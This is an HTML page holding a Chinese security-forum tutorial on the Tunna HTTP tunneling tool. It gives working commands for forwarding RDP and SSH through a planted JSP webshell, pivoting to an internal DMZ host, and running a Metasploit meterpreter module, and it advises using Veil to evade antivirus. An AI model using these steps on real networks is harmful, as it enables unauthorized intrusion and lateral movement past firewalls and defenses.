@@ -1,0 +1,211 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>tunna工具使用实例</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>tunna工具使用实例</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-09-22 16:43:13
+
+<br>
+
+浏览：4897
+
+&nbsp;&nbsp;
+
+评论：3
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">tunna工具使用实例</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-09-22 16:43:13</span>
+<span class="meta_comments"><a href="articles-31459.html#comments">3</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">4897</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+转自：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdrops.wooyun.org%2Ftools%2F650" target="_blank">http://drops.wooyun.org/tools/650</a><br>
+<br>
+<strong><font size="6">原理:就是个HTTP tunneling工具</font></strong><br>
+<br>
++-------------------------------------------+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;+-------------------------------------------+<br>
+| Local Host&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;|&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;| Remote Host&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; |<br>
+|-------------------------------------------|&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|-------------------------------------------|<br>
+|&nbsp; &nbsp;+----------+&nbsp; &nbsp;&nbsp; &nbsp; +------------+&nbsp; &nbsp;&nbsp; &nbsp; |&nbsp; &nbsp;+-------------+&nbsp; &nbsp;|&nbsp; &nbsp;+------------+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;+----------+&nbsp; &nbsp;&nbsp; &nbsp;|<br>
+|&nbsp; &nbsp;|Client App|+-----&gt;|Local Proxy |&lt;==========|&nbsp;&nbsp;Firewall&nbsp; &nbsp;|======&gt;|&nbsp;&nbsp;Webshell&nbsp;&nbsp;|+------&gt;|Server App|&nbsp; &nbsp;&nbsp; &nbsp;|<br>
+|&nbsp; &nbsp;+----------+&nbsp; &nbsp;&nbsp; &nbsp; +------------+&nbsp; &nbsp;&nbsp; &nbsp; |&nbsp; &nbsp;+-------------+&nbsp; &nbsp;|&nbsp; &nbsp;+------------+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;+----------+&nbsp; &nbsp;&nbsp; &nbsp;|<br>
++-------------------------------------------+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;+------------------------------------------ +<br>
+<br>
+可以看出该工具先使用proxy.py监听本地一个端口,然后连接部署在远程WEB的webshell,远端的webshell会把端口转发请求转发到本地或者本地内网远程的主机,从而实现HTTP tunneling.这对于内网入侵来说,是很有用的一个工具.<br>
+<br>
+该工具看起来是不是有似曾相识的感觉,恩.其实和reduh原理是一样的,不过tunna更稳定,速度更快.<br>
+<br>
+下载地址是:<br>
+<br>
+<br>
+<br>
+下面讲解4个实例,就能掌握该工具使用方法了.<br>
+<br>
+<strong><font size="6">实例1:</font></strong><br>
+<br>
+网站对外只开放了80端口,其他的端口都是关闭的,通过CVE-2013-225得到JSP的WEBSHELL后,上传conn.jsp,做转发,实现连接本机的其他端口.<br>
+<br>
+直接扫描发现3389是关闭的<br>
+<br>
+<div class="quote"><blockquote>mickey@pentest:~# nmap -sS -p3389 219.x.x.x<br>
+<br>
+Starting Nmap 6.40 ( <a href="https://www.t00ls.com/" target="_blank">http://nmap.org</a> ) at 2013-09-26 22:47 EDT<br>
+Nmap scan report for 219.x.x.x<br>
+Host is up (0.0088s latency).<br>
+PORT&nbsp; &nbsp;&nbsp;&nbsp;STATE SERVICE<br>
+3389/tcp close&nbsp;&nbsp;</blockquote></div><br>
+
+<br>
+通过webshell上传conn.jsp到主机上,本地开始连接<div id="code0"><pre><code>python proxy.py -u [url]http://219.x.x.x/conn.jsp[/url] -l 1234 -r 3389 -v</code></pre></div>参数含义如下:<br>
+<br>
+<div class="quote"><blockquote>-l 表示本地监听的端口<br>
+-r 远程要转发的端口<br>
+-v 详细模式</blockquote></div><br>
+
+<br>
+然后本地执行<div id="code1"><pre><code>rdesktop 127.0.0.1:1234</code></pre></div>就可以连接到目标的3389了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1509/1509221647f6b857162a3eb007.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1509/1509221647f6b857162a3eb007.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="6">实例2:</font></strong><br>
+<br>
+对于有些服务,比如SSH,还需要添加-s参数,才能保证连接的时候不会中断.<div id="code2"><pre><code>python proxy.py -u [url]http://219.x.x.x/conn.jsp[/url] -l 1234 -r 22 -v -s<br>
+<br>
+ssh localhost -p 1234</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1509/1509221647b252879671d89fa1.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1509/1509221647b252879671d89fa1.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="6">实例3:</font></strong><br>
+<br>
+场景:已经得到DMZ区的一台主机的JSPSHELL,该主机的内网IP是172.16.100.20,通过查点,发现DMZ区还有其他的主机(172.16.100.20),并且开放了3389,我们想利用HTTP tunneling,连接到172.16.100.20的3389,命令如下<div id="code3"><pre><code>python2.7 proxy.py -u [url]http://219.x.x.x/conn.jsp[/url] -l 1234 -a 172.16.100.20 -r 3389</code></pre></div>这里多了一个-a参数,意义是要转发的IP<br>
+<br>
+<strong><font size="6">实例4:</font></strong><br>
+<br>
+对于喜欢metasploit的朋友,该工具也支持,不过如果对方有杀软的话,建议先用veil做好meterpreter的免杀.<br>
+<br>
+首先把tunna_exploit.rb拷贝到msf的modules/exploits/windows/misc目录.<div id="code4"><pre><code>cp ~/tunna_exploit.rb /root/metasploit-framework/modules/exploits/windows/misc</code></pre></div>然后开始利用<div id="code5"><pre><code>msf &gt; use exploit/windows/misc/tunna_exploit<br>
+msf exploit(tunna_exploit) &gt; set PAYLOAD windows/meterpreter/bind_tcp<br>
+PAYLOAD =&gt; windows/meterpreter/bind_tcp<br>
+msf exploit(tunna_exploit) &gt; set RHOST 1.3.3.7&nbsp;&nbsp;&lt;-- 注意这里是指本地的公网IP<br>
+RHOST =&gt; 1.3.3.7<br>
+msf exploit(tunna_exploit) &gt; set TARGETURI [url]http://219.x.x.x:8080/conn.jsp[/url]<br>
+TARGETURI =&gt; [url]http://219.x.x.x:8080/conn.jsp[/url]<br>
+msf exploit(tunna_exploit) &gt; set VERBOSE true<br>
+VERBOSE =&gt; true<br>
+msf exploit(tunna_exploit) &gt; exploit -j</code></pre></div>tunna除了支持jsp还支持以下环境和脚本<br>
+<br>
+<div class="quote"><blockquote>conn.jsp Tested on Apache Tomcat (windows + linux) conn.aspx Tested on IIS 6+8 (windows server 2003/2012) conn.php Tested on LAMP + XAMPP + IIS (windows + linux)</blockquote></div><br>
+
+<br>
+使用的时候需要注意:metasploit里的脚本只对应metasploit使用.</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
